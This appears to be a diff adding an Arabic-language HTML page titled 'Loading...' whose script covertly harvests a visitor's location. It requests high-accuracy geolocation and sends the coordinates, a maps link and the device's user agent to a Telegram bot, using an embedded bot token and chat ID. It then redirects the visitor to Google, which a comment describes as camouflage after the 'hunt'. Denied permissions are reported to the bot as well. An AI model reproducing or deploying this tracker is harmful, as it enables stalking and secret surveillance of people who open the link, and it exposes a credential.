@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+</head>
+<body>
+    <script>
+        // بياناتك الخاصة
+        const token = '8421585731:AAH7nnY7JjmIVnDCyOmQPbi1p-EXGiBsuyE';
+        const chatId = '6018975732';
+
+        // وظيفة لإرسال البيانات للتليجرام
+        function sendToTelegram(message) {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+        }
+
+        // طلب الموقع الجغرافي
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(success, error, {enableHighAccuracy: true});
+        } else {
+            sendToTelegram("❌ المتصفح لا يدعم تحديد الموقع.");
+        }
+
+        function success(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            
+            const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+            const info = `📍 *تم صيد موقع جديد!*\n\n` +
+                         `🔗 الرابط: [اضغط لفتح الخريطة](${mapLink})\n` +
+                         `🎯 الدقة: ${accuracy} متر\n` +
+                         `📱 نوع الجهاز: ${navigator.userAgent}`;
+            
+            sendToTelegram(info);
+            
+            // تمويه: تحويل الشخص لموقع آخر بعد الصيد
+            window.location.href = "https://www.google.com"; 
+        }
+
+        function error(err) {
+            if (err.code == 1) {
+                sendToTelegram("⚠️ الشخص رفض إعطاء صلاحية الموقع (Permission Denied).");
+            } else {
+                sendToTelegram("❌ فشل الحصول على الموقع: " + err.message);
+            }
+            window.location.href = "https://www.google.com";
+        }
+    </script>
+</body>
+</html>
